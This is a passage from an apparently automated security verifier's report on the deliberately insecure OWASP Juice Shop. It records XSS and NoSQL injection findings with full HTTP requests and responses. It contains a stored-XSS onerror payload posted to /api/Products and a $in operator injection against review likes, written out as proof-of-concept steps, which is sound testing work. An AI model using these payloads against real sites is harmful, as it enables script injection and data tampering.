+        \ timeout=5\ntransfer-encoding: chunked\n\n<!--\n  ~ Copyright (c) 2014-2026\
+        \ Bjoern Kimminich & the OWASP Juice Shop contributors.\n  ~ SPDX-License-Identifier:\
+        \ MIT\n  -->\n\n<!doctype html>\n<html lang=\"en\" data-beasties-container>\n\
+        <head>\n  <meta charset=\"utf-8\">\n  <title>OWASP Juice Shop</title>\n  <meta\
+        \ name=\"description\" content=\"Probably the most modern and sophisticated\
+        \ insecure web application\">\n  <meta name=\"viewport\" content=\"width=device-width,\
+        \ initial-scale=1\">\n  <link rel=\"preconnect\" href=\"https://fonts.googleapis.com\"\
+        >\n  <link rel=\"preconnect\" href=\"https://fonts.gstatic.com\" crossorigin>\n\
+        \  <style>@font-face{font-family:'VT323';font-style:normal;font-weight:400;font-display:swap;src:url(https://fonts.gstatic.com/s/vt323/v18/pxiKyp0ihIEF2isQFJXGdg.woff2)\
+        \ format('woff2');unicode-range:U+0102-0103, U+0110-0111, U+0128-0129, U+0168-0169,\
+        \ U+01A0-01A1, U+01AF-01B0, U+0300-0301, U+0303-0304, U+0308-0309, U+0323,\
+        \ U+0329, U+1EA0-1EF9, U+20AB;}@font-face{font-family:'VT323';font-style:normal;font-weight:400;font-display:swap;src:url(https://fonts.gstatic.com/s/vt323/v18/pxiKyp0ihIEF2isRFJXGdg.woff2)\
+        \ format('woff2');unicode-range:U+0100-02BA, U+02BD-02C5, U+02C7-02CC, U+02CE-02D7,\
+        \ U+02DD-02FF, U+0304, U+0308, U+0329, U+1D00-1DBF, U+1E00-1E9F, U+1EF2-1EFF,\
+        \ U+2020, U+20A0-20AB, U+20AD-20C4, U+2113, U+2C60-2C7F, U+A720-A7FF;}@font-face{font-family:'VT323';font-style:normal;font-weight:400;font-display:swap;src:url(https://fonts.gstatic.com/s/vt323/v18/pxiKyp0ihIEF2isfFJU.woff2)\
+        \ format('woff2');unicode-range:U+0000-00FF, U+01\n[… characters 1 to 1500\
+        \ shown of a 9984-byte answer; full response in evidence/T-027-poc.har]"
+      role: outcome
+      role_label: Admin opens administration page; payload executes as alert dialog
+      request_excerpt: GET / HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: text/html; charset=UTF-8'
+      facts:
+      - 'Verifier''s observation: marker executed'
+    presentation:
+      composed_by: test-agent
+      summary: An attacker registered an account whose email field contained an HTML/script
+        payload with marker vrf26085574014ae832. When an administrator opened the
+        administration page, the stored email was rendered as trusted HTML and the
+        injected script executed, popping an alert with the marker value, proving
+        stored XSS in the admin user list.
+      left_out:
+      - the excerpt of step 3, which is not an exact quote from its recorded answer
+      - mark 1, which is not in the URL-decoded request of step 2
+      - mark 2, which is not in the answer shown of step 3
+    why:
+      lead: Cross-site scripting, because a script sent in the request ran in the
+        browser.
+      checks:
+      - ok: true
+        name: Why this proves it
+        text: The browser showed a dialog with the Verifier's random marker. Only
+          a script that ran can produce it; a payload that is merely reflected in
+          the answer does not count.
+      closing: The Verifier checked this in code against the recorded steps; a model's
+        verdict alone never confirms.
+  planning: []
+  evidence_review:
+    status: clear
+    rounds: 0
+    reviews: 1
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Evidence text and layout checks passed; no screenshot shown to the model
+      (no screenshot was cleared: its page text held a credential value or marker-file
+      content, or could not be read).'
+    issues: []
+    presentations: []
+    variants:
+    - T-027
+  technical_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    inspected_steps: []
+    reason: A confirmed verdict whose proof check passed is not reviewed (VER-046).
+    issues: []
+  selection_reason: null
+  target_location:
+    source_file: frontend/src/app/administration/administration.component.ts
+    source_line: null
+  request_sources:
+  - verifier-derived
+  timing:
+    started: '2026-12-25T11:49:57.995668Z'
+    finished: '2026-12-25T11:51:10.559093Z'
+  readiness: uncertain
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  confirmed_in_code: true
+- result_id: VF-005
+  finding_ref:
+    id: T-078
+    match_key: models/product.ts|CWE-79
+    instance: models/product.ts:54
+    title: Model setters skip sanitization when flags enabled — models/product.ts:54
+    cwe: CWE-79
+    variant: null
+    variant_digest: null
+  class: xss
+  eligibility:
+    status: dynamic
+    reason: 'proof: browser-execution'
+  verdict: inconclusive
+  confidence: low
+  rationale: 'indicative, not proven: The POST /api/Products write (step 8) stored
+    the payload unescaped in the description field, consistent with restfulXssChallenge
+    being enabled (no sanitization applied to the raw <img onerror> payload). However,
+    the two browser_check attempts against the search page (steps 9-10) did not demonstrate
+    execution: no execution_contexts or dialogs were recorded, and the checks were
+    disrupted by blocked/timed-out socket.io polling requests rather than a clean
+    render. Without an executed marker alert observed in the browser, confirmed status
+    cannot be granted per the XSS proof requirement. No further browser_check budget
+    remains to retry with a different route or wait parameters. Earlier proof attempt
+    was not accepted: the browser did not complete an unblocked execution attempt'
+  proof:
+    checked: false
+    contract: 3
+    missing:
+    - the browser did not complete an unblocked execution attempt
+    claimed: not-reproducible
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations:
+  - Step 8 shows the Product description stored raw/unsanitized, matching the finding's
+    described vulnerable setter behavior under restfulXssChallenge.
+  - Steps 9 and 10 attempted to render the stored payload via the search page but
+    did not observe script execution (executed:false, no dialogs, no execution_contexts).
+  - Socket.io polling requests were blocked or timed out during both browser checks,
+    which may have interfered with full page rendering.
+  - 'HTTP evidence composed by the Verifier: the test agent composed no presentation.'
+  - 'Own test record: created with POST /api/Products, declared in server.ts, a request
+    outside this finding''s file (VER-008).'
+  - 'Prerequisite read: GET /#/search?q=vrf08e44c19-product, a request this finding''s
+    test needed but the assessment does not name (VER-047).'
+  - 'Prerequisite read: GET /#/search?q=vrf08e44c19, a request this finding''s test
+    needed but the assessment does not name (VER-047).'
+  - 'Derived request: POST /api/Products, resolved from the source for the write the
+    agent sends or names. Reason: server.ts:399 declares it; derived by the Verifier
+    for the write the agent sends or names (VER-008)'
+  limits_hit: null
+  evidence:
+  - kind: har
+    path: evidence/T-078-poc.har
+    redacted: true
+    sha256: a5fa97e330dfb65a388a454e00a76f92e695b03aa7a6212c938caae34c72e9ef
+    note: may show target data; review before sharing
+  - kind: screenshot
+    path: evidence/T-078-model-setters-skip-sanitization-when-flags-enabled-http-1.png
+    sha256: 047eb4c3f94947d09ba55a755f628ec8f58e5d046d55c08d6d4cab3c3c9b8cc3
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 4
+    composed_by: verifier
+  poc:
+    file: evidence/T-078-poc.har
+    steps:
+    - step: 8
+      line: http_request POST http://127.0.0.1:32768/api/Products as account-1 → 201,
+        306 bytes
+      decisive: true
+    - step: 9
+      line: browser_check GET /#/search?q=vrf08e44c19-product as anonymous → 200,
+        9984 bytes, marker not executed, 29 requests
+      decisive: true
+    - step: 10
+      line: browser_check GET /#/search?q=vrf08e44c19 as anonymous → 200, 9984 bytes,
+        marker not executed, 29 requests
+      decisive: true
+    shown:
+    - step: 8
+      request: 'POST /api/Products HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 120
+
+        content-type: application/json
+
+
+        {"name":"vrf08e44c19-product","description":"<img src=x onerror=\"alert(''vrf08e44c19''.concat(''73c82616''))\">","price":1}'
+      elapsed_ms: 24
+      response: 'HTTP/1.1 201 Created
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        location: /api/Products/57
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 306
+
+        etag: W/"132-mEARg/T/0lso4GnAsXo6PaFvGXc"
+
+        vary: Accept-Encoding
+
+        date: Fri, 25 Dec 2026 11:52:27 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"status":"success","data":{"id":57,"name":"vrf08e44c19-product","description":"<img
+        src=x onerror=\"alert(''vrf08e44c19''.concat(''73c82616''))\">","price":1,"updatedAt":"2026-12-25T11:52:27.534Z","createdAt":"2026-12-25T11:52:27.534Z","deluxePrice":null,"image":null,"alternateImages":null,"deletedAt":null}}'
+      role: attack
+      role_label: carries the XSS payload
+      request_excerpt: 'POST /api/Products HTTP/1.1
+
+        authorization: [identity account-1]
+
+        content-type: application/json
+
+
+        {"name":"⟦vrf08e44c19⟧-product","description":"<img src=x onerror=\"alert(''⟦vrf08e44c19⟧''.concat(''73c82616''))\">","price":1}'
+      response_excerpt: 'HTTP/1.1 201 Created
+
+        location: /api/Products/57
+
+        content-type: application/json; charset=utf-8
+
+
+        {"status":"success","data":{"id":57,"name":"⟦vrf08e44c19⟧-product","description":"<img
+        src=x onerror=\"alert(''⟦vrf08e44c19⟧''.concat(''73c82616''))\">","price":1,"updatedAt":"2026-12-25T11:52:27.534Z","createdAt":"2026-12-25T11:52:27.534Z","deluxePrice":null,"image":null,"alternateImages":null,"deletedAt":null}}'
+      facts: []
+    - step: 9
+      request: 'GET / HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/jxl,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+
+        upgrade-insecure-requests: 1
+
+        user-agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like
+        Gecko) HeadlessChrome/158.0.0.0 Safari/537.36
+
+        sec-ch-ua: "Chromium";v="158", "Not.A/Brand";v="24", "Google Chrome";v="158"
+
+        sec-ch-ua-mobile: ?0
+
+        sec-ch-ua-platform: "Linux"
+
+
+        '
+      elapsed_ms: 5
+      response: "HTTP/1.1 200 OK\naccess-control-allow-origin: *\nx-content-type-options:\
+        \ nosniff\nx-frame-options: SAMEORIGIN\npermissions-policy: payment=(self)\n\
+        x-recruiting: /#/jobs\naccept-ranges: bytes\ncache-control: public, max-age=0\n\
+        last-modified: Sat, 28 Nov 2026 22:27:22 GMT\netag: W/\"2700-1a224452910\"\
+        \ncontent-type: text/html; charset=UTF-8\nvary: Accept-Encoding\ncontent-encoding:\
+        \ gzip\ndate: Fri, 25 Dec 2026 11:52:34 GMT\nconnection: keep-alive\nkeep-alive:\
+        \ timeout=5\ntransfer-encoding: chunked\n\n<!--\n  ~ Copyright (c) 2014-2026\
+        \ Bjoern Kimminich & the OWASP Juice Shop contributors.\n  ~ SPDX-License-Identifier:\
+        \ MIT\n  -->\n\n<!doctype html>\n<html lang=\"en\" data-beasties-container>\n\
+        <head>\n  <meta charset=\"utf-8\">\n  <title>OWASP Juice Shop</title>\n  <meta\
+        \ name=\"description\" content=\"Probably the most modern and sophisticated\
+        \ insecure web application\">\n  <meta name=\"viewport\" content=\"width=device-width,\
+        \ initial-scale=1\">\n  <link rel=\"preconnect\" href=\"https://fonts.googleapis.com\"\
+        >\n  <link rel=\"preconnect\" href=\"https://fonts.gstatic.com\" crossorigin>\n\
+        \  <style>@font-face{font-family:'VT323';font-style:normal;font-weight:400;font-display:swap;src:url(https://fonts.gstatic.com/s/vt323/v18/pxiKyp0ihIEF2isQFJXGdg.woff2)\
+        \ format('woff2');unicode-range:U+0102-0103, U+0110-0111, U+0128-0129, U+0168-0169,\
+        \ U+01A0-01A1, U+01AF-01B0, U+0300-0301, U+0303-0304, U+0308-0309, U+0323,\
+        \ U+0329, U+1EA0-1EF9, U+20AB;}@font-face{font-family:'VT323';font-style:normal;font-weight:400;font-display:swap;src:url(https://fonts.gstatic.com/s/vt323/v18/pxiKyp0ihIEF2isRFJXGdg.woff2)\
+        \ format('woff2');unicode-range:U+0100-02BA, U+02BD-02C5, U+02C7-02CC, U+02CE-02D7,\
+        \ U+02DD-02FF, U+0304, U+0308, U+0329, U+1D00-1DBF, U+1E00-1E9F, U+1EF2-1EFF,\
+        \ U+2020, U+20A0-20AB, U+20AD-20C4, U+2113, U+2C60-2C7F, U+A720-A7FF;}@font-face{font-family:'VT323';font-style:normal;font-weight:400;font-display:swap;src:url(https://fonts.gstatic.com/s/vt323/v18/pxiKyp0ihIEF2isfFJU.woff2)\
+        \ format('woff2');unicode-range:U+0000-00FF, U+01\n[… characters 1 to 1500\
+        \ shown of a 9984-byte answer; full response in evidence/T-078-poc.har]"
+      role: attack
+      role_label: carries the XSS payload
+      request_excerpt: 'GET / HTTP/1.1
+
+
+        '
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: text/html; charset=UTF-8
+
+
+        [page source omitted: the browser observation above decides the XSS test;
+        full record in HAR]'
+      facts:
+      - 'opened in the browser: /#/search?q=vrf08e44c19-product'
+      - 'XSS payload ran in the browser: no'
+    - step: 10
+      request: 'GET / HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/jxl,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+
+        upgrade-insecure-requests: 1
+
+        user-agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like
+        Gecko) HeadlessChrome/158.0.0.0 Safari/537.36
+
+        sec-ch-ua: "Chromium";v="158", "Not.A/Brand";v="24", "Google Chrome";v="158"
+
+        sec-ch-ua-mobile: ?0
+
+        sec-ch-ua-platform: "Linux"
+
+
+        '
+      elapsed_ms: 6
+      response: "HTTP/1.1 200 OK\naccess-control-allow-origin: *\nx-content-type-options:\
+        \ nosniff\nx-frame-options: SAMEORIGIN\npermissions-policy: payment=(self)\n\
+        x-recruiting: /#/jobs\naccept-ranges: bytes\ncache-control: public, max-age=0\n\
+        last-modified: Sat, 28 Nov 2026 22:27:22 GMT\netag: W/\"2700-1a224452910\"\
+        \ncontent-type: text/html; charset=UTF-8\nvary: Accept-Encoding\ncontent-encoding:\
+        \ gzip\ndate: Fri, 25 Dec 2026 11:52:55 GMT\nconnection: keep-alive\nkeep-alive:\
+        \ timeout=5\ntransfer-encoding: chunked\n\n<!--\n  ~ Copyright (c) 2014-2026\
+        \ Bjoern Kimminich & the OWASP Juice Shop contributors.\n  ~ SPDX-License-Identifier:\
+        \ MIT\n  -->\n\n<!doctype html>\n<html lang=\"en\" data-beasties-container>\n\
+        <head>\n  <meta charset=\"utf-8\">\n  <title>OWASP Juice Shop</title>\n  <meta\
+        \ name=\"description\" content=\"Probably the most modern and sophisticated\
+        \ insecure web application\">\n  <meta name=\"viewport\" content=\"width=device-width,\
+        \ initial-scale=1\">\n  <link rel=\"preconnect\" href=\"https://fonts.googleapis.com\"\
+        >\n  <link rel=\"preconnect\" href=\"https://fonts.gstatic.com\" crossorigin>\n\
+        \  <style>@font-face{font-family:'VT323';font-style:normal;font-weight:400;font-display:swap;src:url(https://fonts.gstatic.com/s/vt323/v18/pxiKyp0ihIEF2isQFJXGdg.woff2)\
+        \ format('woff2');unicode-range:U+0102-0103, U+0110-0111, U+0128-0129, U+0168-0169,\
+        \ U+01A0-01A1, U+01AF-01B0, U+0300-0301, U+0303-0304, U+0308-0309, U+0323,\
+        \ U+0329, U+1EA0-1EF9, U+20AB;}@font-face{font-family:'VT323';font-style:normal;font-weight:400;font-display:swap;src:url(https://fonts.gstatic.com/s/vt323/v18/pxiKyp0ihIEF2isRFJXGdg.woff2)\
+        \ format('woff2');unicode-range:U+0100-02BA, U+02BD-02C5, U+02C7-02CC, U+02CE-02D7,\
+        \ U+02DD-02FF, U+0304, U+0308, U+0329, U+1D00-1DBF, U+1E00-1E9F, U+1EF2-1EFF,\
+        \ U+2020, U+20A0-20AB, U+20AD-20C4, U+2113, U+2C60-2C7F, U+A720-A7FF;}@font-face{font-family:'VT323';font-style:normal;font-weight:400;font-display:swap;src:url(https://fonts.gstatic.com/s/vt323/v18/pxiKyp0ihIEF2isfFJU.woff2)\
+        \ format('woff2');unicode-range:U+0000-00FF, U+01\n[… characters 1 to 1500\
+        \ shown of a 9984-byte answer; full response in evidence/T-078-poc.har]"
+      role: attack
+      role_label: carries the XSS payload
+      request_excerpt: 'GET / HTTP/1.1
+
+
+        '
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: text/html; charset=UTF-8
+
+
+        [page source omitted: the browser observation above decides the XSS test;
+        full record in HAR]'
+      facts:
+      - 'opened in the browser: /#/search?q=vrf08e44c19'
+      - 'XSS payload ran in the browser: no'
+    presentation:
+      composed_by: verifier
+      reason: the test agent composed no presentation
+  planning: []
+  evidence_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Review not started: no confirmed variant to present.'
+    issues: []
+    presentations: []
+    variants:
+    - T-078
+  technical_review:
+    status: clear
+    rounds: 0
+    reviews: 1
+    inspected_steps: []
+    reason: No unresolved technical objections in the reviewed attempts.
+    issues: []
+    observations:
+    - step: 8
+      status: observed
+      review: 1
+      summary: POST /api/Products with account-1 stored the <img onerror> payload
+        verbatim in the description field (201, unsanitized echo), consistent with
+        restfulXssChallenge enabling the unsanitized setter branch at models/product.ts:54.
+    - step: 9
+      status: open
+      review: 1
+      summary: browser_check against the search page did not record execution_contexts
+        or dialogs; socket.io polling requests were blocked/timed out, so the render/execution
+        of the stored payload was not actually observed.
+    - step: 10
+      status: open
+      review: 1
+      summary: Second browser_check attempt (different query) also failed to complete
+        an unblocked render cycle, leaving execution of the marker payload unconfirmed
+        and no further browser_check budget available.
+  selection_reason: null
+  target_location:
+    source_file: models/product.ts
+    source_line: null
+  request_sources:
+  - verifier-derived
+  timing:
+    started: '2026-12-25T11:51:16.120727Z'
+    finished: '2026-12-25T11:53:38.564855Z'
+  readiness: uncertain
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  weakness_in_code: true
+- result_id: VF-006
+  finding_ref:
+    id: T-079
+    match_key: frontend/src/app/data-export/data-export.component.ts|CWE-79
+    instance: frontend/src/app/data-export/data-export.component.ts:72
+    title: DOM XSS — data-export.component.ts:72
+    cwe: CWE-79
+    variant: null
+    variant_digest: null
+  class: xss
+  eligibility:
+    status: dynamic
+    reason: 'proof: browser-execution'
+  verdict: inconclusive
+  confidence: low
+  rationale: 'Source confirms the sink: data-export.component.ts:72 passes data.userData
+    unescaped to document.write. Server-side (routes/dataExport.ts) composes userData
+    from username, email, orders, reviews, and memories. The only evidenced attacker-writable
+    field (review message/author via routes/createProductReviews.ts) was refused by
+    the controller as out of this finding''s declared scope (no route declared for
+    this finding, and a derive_request citing that file was also refused as not a
+    recorded local import of the finding''s evidence file data-export.component.ts).
+    No evidenced in-scope write route exists for username, email, or memory caption
+    fields either. Without a permitted write to seed an attacker-controlled value
+    into userData, the document.write sink cannot be exercised via browser_check,
+    so execution cannot be proven.'
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations:
+  - 'Sink confirmed in source: data-export.component.ts:72 document.write(this.userData)
+    unescaped.'
+  - Server composition of userData traced to reviews/memories/username/email in routes/dataExport.ts.
+  - Attempted write via /rest/products/1/reviews (evidenced in routes/createProductReviews.ts)
+    was refused by the controller as outside this finding's declared scope.
+  - No evidenced in-scope write route exists for the other userData-contributing fields.
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Review not started: no confirmed variant to present.'
+    issues: []
+    presentations: []
+    variants:
+    - T-079
+  technical_review:
+    status: needs-attention
+    rounds: 1
+    reviews: 2
+    inspected_steps: []
+    reason: Technical objections remain; correction rounds or test steps are exhausted.
+    issues:
+    - code: coverage
+      detail: The test only attempted to seed data.userData via the review-creation
+        route, which was refused as out of scope. It did not check whether username
+        (set at registration/profile update) or memory caption (set via memory creation)
+        could be set to an attacker-controlled payload through an in-scope route,
+        even though both fields flow unescaped into the same document.write sink per
+        the routes/dataExport.ts trace in step 4.
+      question: Is there an in-scope route for updating username or creating a memory
+        caption with attacker-controlled HTML/script that could be used to seed data.userData,
+        allowing a browser_check against the document.write sink in data-export.component.ts:72?
+    observations:
+    - step: 1
+      status: observed
+      review: 1
+      summary: 'Confirms the sink: userData from export response is written unescaped
+        via window.open().document.write(), with no sanitization applied.'
+    - step: 4
+      status: observed
+      review: 1
+      summary: Server composes userData from username, email, orders, reviews (message/author),
+        and memories (caption), establishing candidate injection points.
+    - step: 7
+      status: open
+      review: 1
+      summary: Attempt to derive a request to the review-creation route to seed a
+        payload was refused as outside this finding's declared evidence/routes, leaving
+        the exploit unconfirmed.
+    - step: 4
+      status: observed
+      review: 2
+      summary: routes/dataExport.ts composes userData from username, email, memories
+        (caption), and reviews, all flowing unescaped into the client-side document.write
+        sink.
+    - step: 7
+      status: open
+      review: 2
+      summary: derive_request to seed reviews via createProductReviews.ts was refused
+        as out of scope, leaving the reachability of the sink with attacker-controlled
+        content untested via any route.
+    - step: 8
+      status: open
+      review: 2
+      summary: http_request POST to /rest/products/1/reviews was refused as having
+        no matching route in this finding, so no payload reached the sink in this
+        variant.
+  selection_reason: null
+  target_location:
+    source_file: frontend/src/app/data-export/data-export.component.ts
+    source_line: null
+  request_sources: []
+  timing:
+    started: '2026-12-25T11:53:38.577147Z'
+    finished: '2026-12-25T11:55:32.182510Z'
+  readiness: uncertain
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  weakness_in_code: true
+- result_id: VF-007
+  finding_ref:
+    id: T-131
+    match_key: frontend/src/app/score-board/score-board.component.ts|CWE-79
+    instance: frontend/src/app/score-board/score-board.component.ts:103
+    title: Challenge descriptions trusted as HTML on score — score-board.component.ts:103
+    cwe: CWE-79
+    variant: null
+    variant_digest: null
+  class: xss
+  eligibility:
+    status: dynamic
+    reason: 'proof: browser-execution'
+  verdict: inconclusive
+  confidence: low
+  rationale: 'The sink (bypassSecurityTrustHtml on challenge.description, score-board.component.ts:103)
+    is confirmed in source, but no evidenced route allows writing/altering a challenge
+    description to deliver a payload into that sink. The only matching API path, /api/Challenges/:id,
+    is explicitly protected by security.denyAll() for all methods (server.ts:404),
+    meaning no PUT/PATCH/POST exists to modify a challenge''s description at runtime.
+    No form, admin panel, or other write path to challenge descriptions was found
+    in source. Without an evidenced write path, the finding''s own unknown (''No attacker
+    write path to challenge descriptions is evidenced'') stands confirmed as a gap:
+    we cannot inject the marker payload into a challenge description to test execution
+    via browser_check, and sending an unrelated write would not satisfy the finding''s
+    proof requirements (stored payload via a POST that creates/alters the targeted
+    record, per finding route evidence). This is a missing-prerequisite situation
+    rather than a disproof of the sanitizer-bypass sink itself.'
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations:
+  - Sink confirmed at score-board.component.ts:103 via bypassSecurityTrustHtml(challenge.description)
+  - /api/Challenges/:id is denyAll() for all methods per server.ts:404, blocking any
+    write to challenge descriptions
+  - No alternate route found in source for modifying challenge description data
+  - 'Derived request: GET /#/score-board, resolved from the source before the test.
+    Reason: frontend/src/app/app.routing.ts:187 registers this page for a component
+    of frontend/src/app/score-board/score-board.component.ts'
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Review not started: no confirmed variant to present.'
+    issues: []
+    presentations: []
+    variants:
+    - T-131
+  technical_review:
+    status: clear
+    rounds: 0
+    reviews: 1
+    inspected_steps: []
+    reason: No unresolved technical objections in the reviewed attempts.
+    issues: []
+    observations:
+    - step: 3
+      status: observed
+      review: 1
+      summary: 'Confirms the sanitizer-bypass sink exists at score-board.component.ts:
+        challenge.description is passed through bypassSecurityTrustHtml.'
+    - step: 4
+      status: observed
+      review: 1
+      summary: Confirms /api/Challenges/:id is blocked by security.denyAll() for all
+        methods, so no evidenced write path exists to alter a challenge description
+        via that route.
+    - step: 1
+      status: open
+      review: 1
+      summary: No other write path (admin panel, alternate route) to challenge descriptions
+        was found in source search, leaving the question of reachability unresolved
+        rather than disproven.
+  selection_reason: null
+  target_location:
+    source_file: frontend/src/app/score-board/score-board.component.ts
+    source_line: null
+  request_sources:
+  - verifier-derived
+  timing:
+    started: '2026-12-25T11:55:32.189426Z'
+    finished: '2026-12-25T11:56:31.323344Z'
+  readiness: uncertain
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+- result_id: VF-008
+  finding_ref:
+    id: T-087
+    match_key: routes/likeproductreviews.ts|CWE-943
+    instance: routes/likeProductReviews.ts:25
+    title: NoSQL operator injection in review likes — routes/likeProductReviews.ts:25
+    cwe: CWE-943
+    variant: null
+    variant_digest: null
+  class: injection
+  eligibility:
+    status: dynamic
+    reason: 'proof: behavioural-difference'
+  verdict: inconclusive
+  confidence: low
+  rationale: 'indicative, not proven: proof must be collected after the declared plan
+    (VER-011): step 14 precedes the plan in step 16 and must be repeated. Agent''s
+    claim: The id field of POST /rest/products/reviews is used unsanitized as the
+    MongoDB _id predicate in findOne/update. Sending id as a NoSQL operator object
+    such as {"$in":["<realId>"]} causes the query to match the targeted review (confirmed
+    by the backend returning 403 ''Not allowed'' - the already-liked-by-this-user
+    branch - rather than 404), exactly as a plain equality match would, while a non-matching
+    value wrapped in the same $in operator ({"$in":["<marker-based-nonexistent-id>"]})
+    returns 404 ''Not found''. This is a stable behavioural split: 403 (document found
+    via operator predicate) vs 404 (operator predicate found nothing), observed consistently
+    across two independently accepted plans (steps 14 and 18 for the true/matching
+    operator object, step 21 for the false/non-matching one), demonstrating that req.body.id
+    is interpreted as a query operator rather than a literal id value, i.e. NoSQL
+    operator injection at the findOne/update _id sink as described in the finding.'
+  proof:
+    checked: false
+    contract: 3
+    missing:
+    - 'proof must be collected after the declared plan (VER-011): step 14 precedes
+      the plan in step 16 and must be repeated'
+    claimed: confirmed
+  identities_used:
+  - account-1
+  state_changes: []
+  deviation: null
+  observations:
+  - The already-liked check causes true-matching operator injections to surface as
+    403 rather than 200, but this still proves the operator was evaluated as a query
+    predicate matching the real document, since non-matching operator objects consistently
+    return 404 instead.
+  - 'HTTP evidence composed by the Verifier: the test agent composed no presentation.'
+  - 'Prerequisite read: GET /rest/products/1/reviews, a request this finding''s test
+    needed but the assessment does not name (VER-047).'
+  - 'Experiment without proof: no syntax-breaking metacharacter raised a backend engine
+    error; a generic failure or a validation message is not proof'
+  - 'Experiment without proof: the controls stopped at step 14, where control ''true
+    #1'' was refused (HTTP 403)'
+  - 'Experiment without proof: the controls stopped at step 18, where control ''true
+    #1'' was refused (HTTP 403)'
+  limits_hit: null
+  evidence:
+  - kind: har
+    path: evidence/T-087-poc.har
+    redacted: true
+    sha256: 72ca55e0a50ddbdc8d361e4f2272b4182a9c453b80a44c24cd62c7a16c31f48a
+    note: may show target data; review before sharing
+  - kind: screenshot
+    path: evidence/T-087-nosql-operator-injection-in-review-likes-http-1.png
+    sha256: 70d1042835ccc81984ce2138e2958649e34fb3250141b74133337414e0d48e2e
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 6
+    composed_by: verifier
+    overview: true
+  poc:
+    file: evidence/T-087-poc.har
+    steps:
+    - step: 2
+      line: http_request GET http://127.0.0.1:32768/rest/products/1/reviews as account-1
+        → 200, 369 bytes
+      decisive: false
+    - step: 6
+      line: http_request POST http://127.0.0.1:32768/rest/products/reviews as account-1
+        → 400, 24 bytes
+      decisive: false
+    - step: 7
+      line: http_request POST http://127.0.0.1:32768/rest/products/reviews as account-1
+        → 404, 21 bytes
+      decisive: false
+    - step: 8
+      line: http_request POST http://127.0.0.1:32768/rest/products/reviews as account-1
+        → 400, 24 bytes
+      decisive: false
+    - step: 9
+      line: http_request POST http://127.0.0.1:32768/rest/products/reviews as account-1
+        → 404, 21 bytes
+      decisive: false
+    - step: 13
+      line: http_request POST http://127.0.0.1:32768/rest/products/reviews as account-1
+        → 200, 316 bytes
+      decisive: false
+    - step: 14
+      line: http_request POST http://127.0.0.1:32768/rest/products/reviews as account-1
+        → 403, 23 bytes
+      decisive: true
+    - step: 17
+      line: http_request POST http://127.0.0.1:32768/rest/products/reviews as account-1
+        → 200, 476 bytes
+      decisive: true
+    - step: 18
+      line: http_request POST http://127.0.0.1:32768/rest/products/reviews as account-1
+        → 403, 23 bytes
+      decisive: true
+    - step: 21
+      line: http_request POST http://127.0.0.1:32768/rest/products/reviews as account-1
+        → 404, 21 bytes
+      decisive: true
+    shown:
+    - step: 17
+      request: 'POST /rest/products/reviews HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 49
+
+        content-type: application/json
+
+
+        {"marker":"vrf2d538000","id":"5SDY6tTbavfkZs9Dp"}'
+      elapsed_ms: 161
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 476
+
+        etag: W/"1dc-e9eo3+WhrAlzNJj+K9Pw8GfI4bY"
+
+        vary: Accept-Encoding
+
+        date: Fri, 25 Dec 2026 11:57:27 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"modified":1,"original":[{"message":"Great! We''ll have an apple party. Everyone
